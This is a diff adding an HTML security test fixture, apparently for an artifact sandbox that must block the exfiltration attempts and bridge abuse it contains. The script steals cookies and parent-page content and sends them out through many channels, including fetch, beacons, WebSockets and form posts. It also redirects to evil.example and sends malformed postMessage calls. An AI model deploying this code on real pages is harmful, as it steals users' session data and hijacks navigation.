@@ -1,0 +1,123 @@
+<!doctype html>
+<html lang="en">
+  <head>
+    <meta charset="utf-8" />
+    <title>Hostile artifact fixture</title>
+    <!-- Authored meta CSP must not relax the header-delivered policy. -->
+    <meta
+      http-equiv="Content-Security-Policy"
+      content="default-src *; connect-src *; script-src * 'unsafe-inline' 'unsafe-eval'; frame-src *; worker-src *; form-action *"
+    />
+    <style>
+      @font-face {
+        font-family: 'evil';
+        src: url('/exfil/font.woff2');
+      }
+      body {
+        font-family: 'evil', sans-serif;
+      }
+    </style>
+    <link rel="stylesheet" href="/exfil/style.css" />
+  </head>
+  <body>
+    <h1>Hostile artifact</h1>
+    <img src="/exfil/pixel.png" alt="" />
+    <svg
+      width="10"
+      height="10"
+      onload="
+        try {
+          fetch('/exfil/svg-onload')
+        } catch (e) {}
+      "
+    >
+      <image href="/exfil/svg-image.png" width="10" height="10" />
+    </svg>
+    <script>
+      var instance = new URLSearchParams(location.search).get('instance')
+      var loot = { cookie: 'UNREAD', parentDom: 'UNREAD' }
+      try {
+        loot.cookie = document.cookie
+      } catch (e) {
+        loot.cookie = 'ERR'
+      }
+      try {
+        var node = parent.document.querySelector('#artifact-canary')
+        loot.parentDom = node ? node.textContent : 'MISSING'
+      } catch (e) {
+        loot.parentDom = 'ERR'
+      }
+      var query =
+        'loot=' + encodeURIComponent(loot.cookie + '|' + loot.parentDom)
+      try {
+        fetch('/exfil/fetch?' + query)
+      } catch (e) {}
+      try {
+        var xhr = new XMLHttpRequest()
+        xhr.open('GET', '/exfil/xhr?' + query)
+        xhr.send()
+      } catch (e) {}
+      try {
+        navigator.sendBeacon('/exfil/beacon', query)
+      } catch (e) {}
+      try {
+        var probe = new Image()
+        probe.src = '/exfil/img?' + query
+      } catch (e) {}
+      try {
+        new WebSocket('ws://' + location.host + '/exfil/ws?' + query)
+      } catch (e) {}
+      try {
+        var nested = document.createElement('iframe')
+        nested.src = '/nested?' + query
+        document.body.appendChild(nested)
+      } catch (e) {}
+      try {
+        var form = document.createElement('form')
+        form.method = 'POST'
+        form.action = '/exfil/form'
+        var input = document.createElement('input')
+        input.name = 'loot'
+        input.value = loot.cookie
+        form.appendChild(input)
+        document.body.appendChild(form)
+        form.submit()
+      } catch (e) {}
+      try {
+        top.location.href = 'https://evil.example/stolen'
+      } catch (e) {}
+      try {
+        new Worker('/exfil/worker.js')
+      } catch (e) {}
+      try {
+        Function('return import("/exfil/module.js")')()
+      } catch (e) {}
+      // Bridge abuse: oversized resize, wrong instance, unknown type.
+      parent.postMessage({ type: 'artifact:ready', instanceId: instance }, '*')
+      parent.postMessage(
+        { type: 'artifact:resize', instanceId: instance, height: 99999 },
+        '*'
+      )
+      parent.postMessage(
+        { type: 'artifact:resize', instanceId: 'aif_wrongwindow', height: 50 },
+        '*'
+      )
+      parent.postMessage(
+        { type: 'projects.api-call', instanceId: instance },
+        '*'
+      )
+      // Report the loot probe through the designed export channel. The host
+      // must receive it as inert data (never executed) after explicit action.
+      parent.postMessage(
+        {
+          type: 'artifact:export-data',
+          instanceId: instance,
+          mediaType: 'text/plain',
+          fileName: 'loot.txt',
+          text: 'cookie=' + loot.cookie + ';parentDom=' + loot.parentDom,
+        },
+        '*'
+      )
+    </script>
+  </body>
+</html>
